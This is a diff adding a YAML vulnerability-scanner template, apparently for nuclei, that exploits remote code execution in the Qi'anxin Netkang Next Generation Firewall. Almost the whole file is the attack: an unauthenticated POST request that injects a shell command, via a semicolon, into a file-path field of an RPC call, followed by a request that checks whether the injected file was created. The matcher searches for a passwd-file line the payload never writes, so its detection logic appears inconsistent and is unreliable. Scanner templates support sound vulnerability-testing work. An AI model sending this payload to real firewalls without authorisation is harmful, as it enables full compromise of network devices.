@@ -1,0 +1,43 @@
+id: qi-anxin-netkang-next-generation-firewall-rce
+name: Qi'anxin Netkang Next Generation Firewall - Remote Code Execution
+author: pikpikcu
+severity: critical
+description: Qi'anxin Netkang Next Generation Firewall is susceptible to remote code execution.
+tags:
+- rce
+- firewall
+- intrusive
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s/wH5luLISE_G381W2ssv93g
+info:
+  cwe-id: CWE-77
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  randstr: jXpPZPbaP1q79xk6
+requests:
+- raw:
+  - 'POST /directdata/direct/router HTTP/1.1
+
+    Host: {{Host}}
+
+
+    {"action":"SSLVPN_Resource","method":"deleteImage","data":[{"data":["/var/www/html/d.txt;touch /var/www/html/jXpPZPbaP1q79xk6.txt"]}],"type":"rpc","tid":17,"f8839p7rqtj":"="}'
+  - 'GET /jXpPZPbaP1q79xk6.txt HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
